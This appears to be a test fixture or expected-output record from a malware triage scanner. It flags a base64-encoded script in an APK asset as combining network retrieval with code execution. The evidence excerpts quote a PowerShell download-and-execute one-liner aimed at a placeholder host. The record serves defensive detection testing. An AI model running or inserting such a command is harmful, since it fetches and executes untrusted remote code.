@@ -1,0 +1,34 @@
+{
+  "passed": true,
+  "sample_id": "f56d0792-7212-4443-ad33-efd53d565cd5",
+  "analysis_id": "a798a706-18b6-4809-99f4-f9aaba64eaf0",
+  "malware_triage_score": 40,
+  "security_review_priority": 0,
+  "independent_finding": {
+    "id": "script.download_execute",
+    "title": "Script combines network retrieval and code execution",
+    "points": 40,
+    "origin": "assets/control.txt / base64@0",
+    "transformations": [
+      "utf-8",
+      "base64 \u2192 utf-8 at character 0"
+    ],
+    "evidence": [
+      {
+        "match": "Invoke-WebRequest",
+        "character_offset": 5,
+        "excerpt": "IEX (Invoke-WebRequest 'https://asset-control.invalid/payload')"
+      },
+      {
+        "match": "IEX",
+        "character_offset": 0,
+        "excerpt": "IEX (Invoke-WebRequest 'https://asset-control.invalid/payload')"
+      }
+    ],
+    "interpretation": "Static suspicious pattern; intent and execution are unconfirmed."
+  },
+  "ai_status": "completed",
+  "report_id": "44f156a6-2ff2-583c-9e62-8420c2f48d08",
+  "pdf_pages": 4,
+  "scope": "Inert encoded-script fixture inside a derived APK; no installation or execution."
+}
